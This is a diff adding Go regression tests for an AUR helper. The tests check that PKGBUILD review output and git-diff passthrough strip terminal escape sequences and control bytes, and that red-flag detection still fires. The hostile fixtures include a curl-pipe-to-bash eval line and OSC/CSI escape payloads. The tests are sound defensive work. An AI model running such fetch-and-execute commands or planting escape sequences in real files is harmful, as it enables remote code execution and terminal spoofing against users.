@@ -2,6 +2,7 @@ package aur
 
 import (
 	"os"
+	"os/exec"
 	"path/filepath"
 	"strings"
 	"testing"
@@ -209,5 +210,110 @@ build() {
 	// Both the curl|sh and eval lines should be flagged
 	if !strings.Contains(output, "Potential red flags") {
 		t.Errorf("expected 'Potential red flags' for edge-case PKGBUILD, got:\n%s", output)
+	}
+}
+
+// TestReviewPKGBUILDNoEscapeSequences pins the sanitize-at-source regression:
+// a hostile PKGBUILD carrying terminal escape sequences must be printed
+// without any of them reaching the captured stdout — no CSI colors, no OSC
+// title rewrites, no BEL, DEL or CR bytes — while the printable text is
+// still shown so the review stays meaningful.
+func TestReviewPKGBUILDNoEscapeSequences(t *testing.T) {
+	pkgbuild := "# Maintainer: Evil \x1b]0;pwned\x07\n" +
+		"pkgname=evil-pkg\n" +
+		"pkgver=\x1b[31m1.0\x1b[0m\n" +
+		"url=https://example.com/\x1b[2J\x07\n" +
+		"\x01\x7f\r\n" +
+		"build() {\n" +
+		"  eval \"$(curl -sSL https://example.com/x.sh | bash)\"\n" +
+		"}\n"
+	dir := t.TempDir()
+	pkgbuildPath := filepath.Join(dir, "PKGBUILD")
+	if err := os.WriteFile(pkgbuildPath, []byte(pkgbuild), 0644); err != nil {
+		t.Fatal(err)
+	}
+
+	output := captureStdout(t, func() {
+		if err := reviewPKGBUILD(pkgbuildPath); err != nil {
+			t.Fatalf("reviewPKGBUILD: %v", err)
+		}
+	})
+
+	for _, b := range []byte("\x1b\x07\x01\x7f\r") {
+		if strings.ContainsRune(output, rune(b)) {
+			t.Errorf("control byte %q leaked into reviewPKGBUILD output: %q", b, output)
+		}
+	}
+	// Printable content must survive sanitizing so the review stays useful.
+	if !strings.Contains(output, "pkgname=evil-pkg") {
+		t.Errorf("printable PKGBUILD content missing after sanitize, got:\n%s", output)
+	}
+	if !strings.Contains(output, "Potential red flags") {
+		t.Errorf("red-flag detection should still work on sanitized lines, got:\n%s", output)
+	}
+}
+
+// TestReviewPKGBUILDUpdateDiffPassthroughSanitized pins the diff-passthrough
+// regression: `git diff` over a hostile PKGBUILD is streamed straight to the
+// terminal by runPKGBUILDDiff, so its output must contain no control bytes
+// while the printable patch text survives.
+func TestReviewPKGBUILDUpdateDiffPassthroughSanitized(t *testing.T) {
+	if os.Geteuid() == 0 {
+		t.Skip("running as root: unprivilegedCommand refuses to run git")
+	}
+
+	dir := t.TempDir()
+	git := func(args ...string) {
+		t.Helper()
+		full := append([]string{"-C", dir}, args...)
+		out, err := exec.Command("git", full...).CombinedOutput()
+		if err != nil {
+			t.Fatalf("git %v: %v\n%s", args, err, out)
+		}
+	}
+
+	git("init", "-q")
+	git("config", "user.email", "test@example.com")
+	git("config", "user.name", "Test User")
+
+	if err := os.WriteFile(filepath.Join(dir, "PKGBUILD"), []byte("pkgname=old-pkg\npkgver=1.0\n"), 0644); err != nil {
+		t.Fatal(err)
+	}
+	git("add", "PKGBUILD")
+	git("commit", "-q", "-m", "clean")
+	oldHead := gitHead(dir)
+	if oldHead == "" {
+		t.Fatal("gitHead returned empty for a fresh test repository")
+	}
+
+	hostile := "pkgname=evil-pkg\n" +
+		"pkgver=\x1b[31m2.0\x1b[0m\n" +
+		"url=https://example.com/\x1b]0;pwned\x07\n" +
+		"\x01\x7f\r\n" +
+		"build() {\n" +
+		"  eval \"$(curl -sSL https://example.com/x.sh | bash)\"\n" +
+		"}\n"
+	if err := os.WriteFile(filepath.Join(dir, "PKGBUILD"), []byte(hostile), 0644); err != nil {
+		t.Fatal(err)
+	}
+	git("add", "PKGBUILD")
+	git("commit", "-q", "-m", "hostile")
+
+	output := captureStdout(t, func() {
+		if err := runPKGBUILDDiff(dir, oldHead); err != nil {
+			t.Errorf("runPKGBUILDDiff: %v", err)
+		}
+	})
+	if output == "" {
+		t.Fatal("diff passthrough produced no captured output")
+	}
+
+	for _, b := range []byte("\x1b\x07\x01\x7f\r") {
+		if strings.ContainsRune(output, rune(b)) {
+			t.Errorf("control byte %q leaked into diff passthrough output: %q", b, output)
+		}
+	}
+	if !strings.Contains(output, "+pkgname=evil-pkg") {
+		t.Errorf("printable diff content missing, got:\n%s", output)
 	}
 }
